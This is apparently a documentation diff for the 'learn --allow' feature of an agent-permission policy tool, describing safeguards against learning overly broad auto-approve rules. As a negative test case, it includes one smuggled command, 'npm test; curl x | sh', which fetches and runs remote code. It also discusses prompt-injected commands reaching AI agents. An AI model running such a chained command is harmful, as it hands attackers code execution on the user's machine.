@@ -332,6 +332,7 @@ policyascode learn --write
 | Flag | Meaning |
 |---|---|
 | `--days <n>` | Read sessions from the last `n` days. Default 14. A busy machine can hold gigabytes of logs a week, so a longer window takes longer. |
+| `--allow` | Also suggest `auto_approve` rules for commands a person approved often; see [Allow rules](#allow-rules). |
 | `--write` | Add the suggested rules and tests to `POLICY.md` in a section named "Suggested by policyascode learn". Without it, `learn` only prints. |
 
 `learn` reads the session logs your agents already keep on this machine and suggests rules
@@ -364,6 +365,37 @@ a test made from what the rule names, and `learn` keeps it only when the current
 not already decide the calls it saw as strictly, and when the rule, added at the end of the
 policy, passes its own tests. A `require_approval` suggestion names `role:maintainer`;
 change it to your own approvers.
+
+### Allow rules
+
+With `--allow`, `learn` also suggests an `auto_approve` rule for a command a person keeps approving,
+so they are not asked again. It is stricter than the other suggestions, because a learned allow is
+the way an injected command could become standing permission. A command becomes a rule only when:
+
+- it is one plain command: the tool call held nothing else, no second command, pipe, substitution
+  or redirect;
+- its whole line fits the closed list in `SAFE_SHAPES` (`src/learn/allow.ts`): `git status`,
+  `diff`, `log`, `show`, `branch`, `rev-parse` and `ls-files` with plain flags, `npm test`,
+  `npm run test|lint|typecheck|check|build`, and `tsc --noEmit`. Anything off the list is never
+  learned, however often it is approved;
+- a person approved it 5 times or more, in at least 2 sessions on at least 2 days, and no one ever
+  said no to it;
+- the policy asks about it today, so the rule changes something.
+
+The rule names the exact line (`args.command == 'npm test'`), never a prefix, so it does not allow
+`npm test; curl x | sh` or `npm test extra`; its tests include both. Learned rules go at the end
+of the file, after every deny and approval rule, so a rule above still decides first.
+
+A command that runs a project script (`npm test`, `npm run lint`) is bound to the script: the
+suggestion says which `package.json` script it runs and a short hash of the script's text. Every
+`learn` run after that warns when the script is not the one that was approved, because a rule
+cannot read a script and the hook cannot see inside one. Read the warning, review the script, then
+remove the rule or learn it again.
+
+Not done yet: `learn` does not look at whether the command's text came from a web page or another
+tool result earlier in the session. A command a person approves five times in two sessions is far
+less likely to be an injection, and it is still the person's decision, which is why the rule is a
+suggestion you review and not a change.
 
 Everything happens on this machine. `learn` reads local files, sends nothing, and writes
 only with `--write`. From a command, it prints and writes only the prefix: the program and, for
